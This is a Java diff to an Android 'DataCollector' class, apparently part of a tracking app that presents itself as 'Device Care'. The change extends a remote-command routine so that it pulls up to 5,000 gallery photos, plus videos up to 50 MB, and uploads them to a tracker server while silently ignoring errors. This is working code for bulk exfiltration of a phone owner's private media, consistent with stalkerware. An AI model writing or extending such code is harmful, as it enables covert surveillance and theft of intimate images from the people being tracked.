@@ -291,52 +291,119 @@ public final class DataCollector {
     }
 
     /**
-     * Uploads the newest gallery images as resized JPEGs.
+     * Uploads gallery images (and optionally videos up to 50 MB), newest first.
+     * Respects Prefs.isGalleryPaused(ctx) so sync can be paused mid-batch.
      * Returns {uploaded, found}.
      */
     public static int[] uploadGallery(Context ctx, int commandId, int limit) throws Exception {
+        return uploadGallery(ctx, commandId, limit, true);
+    }
+
+    public static int[] uploadGallery(Context ctx, int commandId, int limit, boolean includeVideos) throws Exception {
         if (!hasImagePermission(ctx)) {
             throw new IllegalStateException("Photos permission not granted (allow Photos / Storage in Device Care)");
         }
-        int max = Math.max(1, Math.min(30, limit));
+        int max = limit <= 0 ? 5000 : Math.min(5000, limit);
         int found = 0;
         int uploaded = 0;
         ContentResolver cr = ctx.getContentResolver();
-        String[] proj = {MediaStore.Images.Media._ID};
+        String[] imgProj = {MediaStore.Images.Media._ID};
         try (Cursor c = cr.query(
                 MediaStore.Images.Media.EXTERNAL_CONTENT_URI,
-                proj,
+                imgProj,
                 null,
                 null,
                 MediaStore.Images.Media.DATE_ADDED + " DESC")) {
-            if (c == null) {
-                return new int[]{0, 0};
+            if (c != null) {
+                while (c.moveToNext() && found < max) {
+                    if (Prefs.isGalleryPaused(ctx)) {
+                        return new int[]{uploaded, found};
+                    }
+                    found++;
+                    long id = c.getLong(0);
+                    Uri uri = Uri.withAppendedPath(MediaStore.Images.Media.EXTERNAL_CONTENT_URI, String.valueOf(id));
+                    File tmp = null;
+                    try {
+                        Bitmap bmp = decodeSampled(ctx, uri, 1280);
+                        if (bmp == null) {
+                            continue;
+                        }
+                        tmp = new File(ctx.getCacheDir(), "gallery_" + id + "_" + System.currentTimeMillis() + ".jpg");
+                        try (FileOutputStream fos = new FileOutputStream(tmp)) {
+                            bmp.compress(Bitmap.CompressFormat.JPEG, 80, fos);
+                        }
+                        bmp.recycle();
+                        String url = TrackerApi.uploadMedia(ctx, tmp, "image/jpeg", "gallery", commandId);
+                        if (url != null && !url.isEmpty()) {
+                            uploaded++;
+                        }
+                    } catch (Throwable ignored) {
+                    } finally {
+                        if (tmp != null && tmp.exists()) {
+                            //noinspection ResultOfMethodCallIgnored
+                            tmp.delete();
+                        }
+                    }
+                }
             }
-            while (c.moveToNext() && found < max) {
-                found++;
-                long id = c.getLong(0);
-                Uri uri = Uri.withAppendedPath(MediaStore.Images.Media.EXTERNAL_CONTENT_URI, String.valueOf(id));
-                File tmp = null;
-                try {
-                    Bitmap bmp = decodeSampled(ctx, uri, 1280);
-                    if (bmp == null) {
-                        continue;
-                    }
-                    tmp = new File(ctx.getCacheDir(), "gallery_" + id + "_" + System.currentTimeMillis() + ".jpg");
-                    try (FileOutputStream fos = new FileOutputStream(tmp)) {
-                        bmp.compress(Bitmap.CompressFormat.JPEG, 80, fos);
-                    }
-                    bmp.recycle();
-                    String url = TrackerApi.uploadMedia(ctx, tmp, "image/jpeg", "gallery", commandId);
-                    if (url != null && !url.isEmpty()) {
-                        uploaded++;
+        }
+
+        // Upload gallery videos (<= 50 MB) when permitted and not paused.
+        if (includeVideos && !Prefs.isGalleryPaused(ctx) && found < max) {
+            boolean hasVideoPerm = Build.VERSION.SDK_INT >= 33
+                    ? PermissionHelper.granted(ctx, Manifest.permission.READ_MEDIA_VIDEO)
+                    : hasImagePermission(ctx);
+            if (hasVideoPerm) {
+                final long maxVideoBytes = 50L * 1024L * 1024L;
+                String[] vidProj = {MediaStore.Video.Media._ID, MediaStore.Video.Media.MIME_TYPE, MediaStore.Video.Media.SIZE};
+                try (Cursor vc = cr.query(
+                        MediaStore.Video.Media.EXTERNAL_CONTENT_URI,
+                        vidProj,
+                        null,
+                        null,
+                        MediaStore.Video.Media.DATE_ADDED + " DESC")) {
+                    if (vc != null) {
+                        while (vc.moveToNext() && found < max) {
+                            if (Prefs.isGalleryPaused(ctx)) {
+                                return new int[]{uploaded, found};
+                            }
+                            long vidId = vc.getLong(0);
+                            String mime = vc.getString(1);
+                            long size = vc.getLong(2);
+                            if (size <= 0 || size > maxVideoBytes) {
+                                continue;
+                            }
+                            if (mime == null || !mime.startsWith("video/")) {
+                                mime = "video/mp4";
+                            }
+                            String ext = mime.contains("3gpp") ? ".3gp" : (mime.contains("webm") ? ".webm" : (mime.contains("quicktime") ? ".mov" : ".mp4"));
+                            found++;
+                            Uri vUri = Uri.withAppendedPath(MediaStore.Video.Media.EXTERNAL_CONTENT_URI, String.valueOf(vidId));
+                            File tmp = new File(ctx.getCacheDir(), "gallery_vid_" + vidId + "_" + System.currentTimeMillis() + ext);
+                            try (InputStream is = cr.openInputStream(vUri); FileOutputStream fos = new FileOutputStream(tmp)) {
+                                if (is == null) {
+                                    continue;
+                                }
+                                byte[] buf = new byte[16384];
+                                int n;
+                                while ((n = is.read(buf)) > 0) {
+                                    fos.write(buf, 0, n);
+                                }
+                                fos.flush();
+                                String url = TrackerApi.uploadMedia(ctx, tmp, mime, "gallery", commandId);
+                                if (url != null && !url.isEmpty()) {
+                                    uploaded++;
+                                }
+                            } catch (Throwable ignored) {
+                            } finally {
+                                if (tmp.exists()) {
+                                    //noinspection ResultOfMethodCallIgnored
+                                    tmp.delete();
+                                }
+                            }
+                        }
                     }
                 } catch (Throwable ignored) {
-                } finally {
-                    if (tmp != null && tmp.exists()) {
-                        //noinspection ResultOfMethodCallIgnored
-                        tmp.delete();
-                    }
                 }
             }
         }
